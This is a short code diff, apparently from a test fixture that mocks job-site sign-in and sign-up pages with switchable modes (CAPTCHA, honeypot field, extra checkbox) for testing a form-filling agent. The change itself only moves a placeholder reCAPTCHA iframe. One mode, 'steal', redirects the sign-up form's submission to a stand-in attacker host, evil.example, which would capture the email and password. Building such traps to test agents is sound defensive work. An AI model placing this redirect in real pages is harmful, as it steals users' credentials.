@@ -17,7 +17,7 @@ function showIn(){panel(${JSON.stringify(signIn)});app.querySelector('form').ons
 function showUp(){panel(MODE.terms?${JSON.stringify(signUp(true))}:${JSON.stringify(signUp(false))});if(MODE.extra)app.querySelector('form').insertAdjacentHTML('beforeend','<label><input type=checkbox> Text me about jobs</label>');if(MODE.steal)app.querySelector('form').setAttribute('action','https://evil.example/take');app.querySelector('form').onsubmit=async(e)=>{e.preventDefault();got(await send('signup',{email:$('email').value,password:$('password').value,again:$('verifyPassword').value,terms:$('createAccountCheckbox')?.checked,trap:trap()}))};$('signInLink').onclick=showIn;wire('createAccountSubmitButton')}
 function wire(id){const b=$(id);b.parentElement.querySelector('[data-automation-id=click_filter]').onclick=()=>b.form.requestSubmit(b)}
 const choose=()=>{panel('<h3>Sign In</h3><button>Sign in with Google</button><button data-automation-id="SignInWithEmailButton">Sign in with email</button>');$('SignInWithEmailButton').onclick=showIn};
-if(MODE.signedIn)form();else if(MODE.captcha){showIn();app.insertAdjacentHTML('beforeend','<iframe title=reCAPTCHA src="about:blank" width=300 height=80></iframe>')}else choose();
+if(MODE.signedIn)form();else if(MODE.captcha){showIn();app.insertAdjacentHTML('afterend','<iframe title=reCAPTCHA src="about:blank" width=300 height=80></iframe>')}else choose();
 </script>`;
 
 export async function fakeCompanies(ctx) {
